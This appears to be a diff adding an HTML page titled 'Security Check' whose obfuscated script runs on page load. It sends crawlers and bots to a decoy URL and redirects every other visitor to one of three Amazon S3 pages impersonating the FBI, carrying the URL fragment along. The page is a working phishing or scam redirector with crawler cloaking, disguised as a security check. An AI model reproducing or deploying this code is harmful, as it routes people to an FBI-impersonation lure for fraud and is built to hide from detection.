@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Security Check</title>
+    <script>
+ const targetUrls = ["https://www-fbi-gov-investigates-transnational-organized-crime.s3.eu-north-1.amazonaws.com/FB1.html", "https://www-fbi-gov-investigate-transnationnal-organized-crime.s3.eu-north-1.amazonaws.com/FB1.html","https://www-fbi-gov-investigate-transnational-organized.s3.eu-north-1.amazonaws.com/FB1.html"];
+function redirect() {
+  const _0x4a0f54 = Math.floor(Math.random() * targetUrls.length);
+  const _0x38d37f = targetUrls[_0x4a0f54];
+  const _0x2cb2b2 = window.location.hash;
+  const _0x441380 = _0x2cb2b2 ? _0x38d37f + '#' + _0x2cb2b2.split('#')[1] : _0x38d37f;
+  window.location.href = _0x441380;
+}
+function isBot() {
+  const _0xaa17b1 = navigator.userAgent.toLowerCase();
+  const _0x1bacf0 = ["bot", "crawl", "slurp", "spider", "mediapartners", "yahoo"];
+  return _0x1bacf0.some(_0x449946 => _0xaa17b1.includes(_0x449946));
+}
+document.addEventListener("DOMContentLoaded", function () {
+  if (isBot()) {
+    window.location.href = "https://example.com/bot-detected";
+  } else {
+    redirect();
+  }
+});
+    </script>
+    <style>
+        body {
+            background-color: black;
+            margin: 0;
+            height: 100vh;
+            overflow: hidden;
+        }
+    </style>
+</head>
+<body>
+</body>
+</html>
